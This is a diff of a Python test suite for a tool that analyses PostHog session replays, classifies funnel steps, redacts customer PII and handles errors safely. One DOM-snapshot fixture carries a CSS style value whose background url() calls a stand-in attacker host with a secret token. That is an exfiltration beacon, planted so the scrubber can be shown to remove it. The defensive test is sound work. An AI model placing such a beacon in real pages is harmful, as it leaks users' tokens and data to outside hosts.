@@ -171,15 +171,17 @@ class TestFunnelClassification(unittest.TestCase):
         self.assertEqual(res["reached_stages"], ["device", "model", "fault"])
 
     def test_price_drop_off_requires_price_visible_signal(self):
-        # wizard_step: resolution and wizard_resolution (before postcode/service reveal) stay at fault
+        # wizard_step: resolution, wizard_resolution (before reveal), and email_quote_clicked (modal open) stay at fault
         non_price = drs.classify_funnel_progress([
             {"event": "wizard_step", "step": "resolution"},
             {"event": "wizard_resolution", "properties": {"route": "repair"}},
             {"event": "wizard_resolution", "properties": {"route": "diagnostic"}},
             {"event": "wizard_resolution", "properties": {"route": "contact"}},
             {"event": "wizard_postcode_entered"},
+            {"event": "email_quote_clicked"},
         ])
         self.assertEqual(non_price["max_step"], "fault")
+        self.assertFalse(non_price["lead_action"])
         self.assertNotIn("price", non_price["reached_stages"])
 
         res = drs.classify_funnel_progress([
@@ -323,6 +325,18 @@ class TestFunnelClassification(unittest.TestCase):
         self.assertFalse(s["converted"])
         self.assertTrue(s["lead_action"])
 
+        # Malformed HogQL row raises fixed error without echoing raw upstream value
+        class BadRowPH:
+            def hogql(self, sql, timeout=60):
+                return [
+                    ("0194b1d2-0001-7000-8000-000000000003", "2026-12-01T10:00:00Z", "SENSITIVE_UPSTREAM_VALUE") + (0,) * 18
+                ]
+
+        with self.assertRaises(RuntimeError) as ctx_bad:
+            drs.query_recent_sessions(BadRowPH(), days=1, max_sessions=5)
+        self.assertEqual(str(ctx_bad.exception), "PostHog HogQL row parse failed")
+        self.assertNotIn("SENSITIVE_UPSTREAM_VALUE", str(ctx_bad.exception))
+
 
 class TestPiiRedactionAndPlainEnglish(unittest.TestCase):
     def test_redacts_email_phone_and_uk_postcode(self):
@@ -399,7 +413,7 @@ class TestPiiRedactionAndPlainEnglish(unittest.TestCase):
                                 "attributes": {
                                     "id": "customer-jane-example",
                                     "class": "qw-input qw-jane-smith customer-jane-example",
-                                    "style": 'background: url(https://evil.example/track?token=CSS_SECRET_TOKEN); content: "Jane Smith"; color: red;',
+                                    "style": '--customer-name: Alice Example; background: url(https://evil.example/track?token=CSS_SECRET_TOKEN); content: "Jane Smith"; color: red;',
                                     "value": "Jane Example",
                                     "placeholder": "Call 07700 900123",
                                     "data-customer": "Jane Example",
@@ -506,6 +520,7 @@ class TestPiiRedactionAndPlainEnglish(unittest.TestCase):
         blob = json.dumps(scrubbed)
         for leak in (
             "secretpass", "user:", "Jane Example", "jane-example", "Jane Smith", "qw-jane-smith",
+            "Alice Example", "--customer-name",
             "Alistair", "Evelyn", "Clara", "Vance", "Hidden Name", "extra_secret", "Jos", "Garc", "Østergaard", "Åsa",
             "CSS_SECRET_TOKEN", "STYLE_TOKEN", "data-customer", "aria-description", "evil.example", "07700900123",
             "12 Baker Street", "42 High Road",
@@ -717,6 +732,32 @@ class TestSafeErrorHandlingAndTransportFailures(unittest.TestCase):
             "PostHog replay request failed (HTTP 502)",
         )
 
+        # CLI returns non-zero exit status when --render-top > 0 and all attempted renders fail
+        fake_session = [{
+            "session_id": "0194b1d2-0001-7000-8000-000000000099",
+            "short_id": "deadbeef1234",
+            "first_ts": "2026-12-01T10:00:00Z",
+            "duration_s": 60,
+            "landing_path": "/pages/prices",
+            "focus_path": "/pages/prices",
+            "priority_tier": 3,
+            "device_type": "mobile",
+            "rage_clicks": 1,
+            "dead_clicks": 0,
+            "max_scroll_pct": 50,
+            "validation_failures": 0,
+            "validation_reasons": [],
+            "out_of_area_hits": 0,
+            "drop_off_step": "pre_wizard",
+            "reached_stages": [],
+            "friction_score": 40,
+        }]
+        with mock.patch.dict("os.environ", {"POSTHOG_API_KEY": "phx_valid_key"}):
+            with mock.patch.object(drs, "query_recent_sessions", return_value=fake_session):
+                with mock.patch.object(drs.PostHogClient, "fetch_session_rrweb_events", side_effect=RuntimeError("PostHog replay request failed (HTTP 502)")):
+                    exit_code = drs.main(["--days", "1", "--render-top", "1", "--dry-run"])
+        self.assertEqual(exit_code, 1)
+
 
 class TestSlackFormattingAndPrioritisation(unittest.TestCase):
     def test_slack_payload_caps_patterns_at_4_and_redacts_encoded_email_paths_and_names(self):
@@ -924,10 +965,9 @@ class TestCroEventsAssetAndSnippet(unittest.TestCase):
         self.assertNotIn("\u2013", snippet)
         self.assertLess(len(snippet), 900)
 
-        # Verify heatmaps are explicitly disabled pre-LCP in layout/theme.liquid posthog.init
+        # Verify layout/theme.liquid does not override PostHog's project heatmap setting
         theme_src = (REPO_ROOT / "layout" / "theme.liquid").read_text(encoding="utf-8")
-        self.assertIn("enable_heatmaps: false", theme_src)
-        self.assertNotIn("enable_heatmaps: true", theme_src)
+        self.assertNotIn("enable_heatmaps", theme_src)
         self.assertIn("__icorrectFlushCroQueue", theme_src)
 
         # Exercise loader callbacks with a throwing appendChild to prove errors never escape
@@ -1284,7 +1324,7 @@ console.log(JSON.stringify({ names: captured.map((e) => e.name), configCalls }))
         )
         res = json.loads(proc.stdout)
         self.assertEqual(res["names"], ["cro_page_context"])
-        self.assertEqual(res["configCalls"], [{"enable_heatmaps": True}])
+        self.assertEqual(res["configCalls"], [])
 
 
 if __name__ == "__main__":
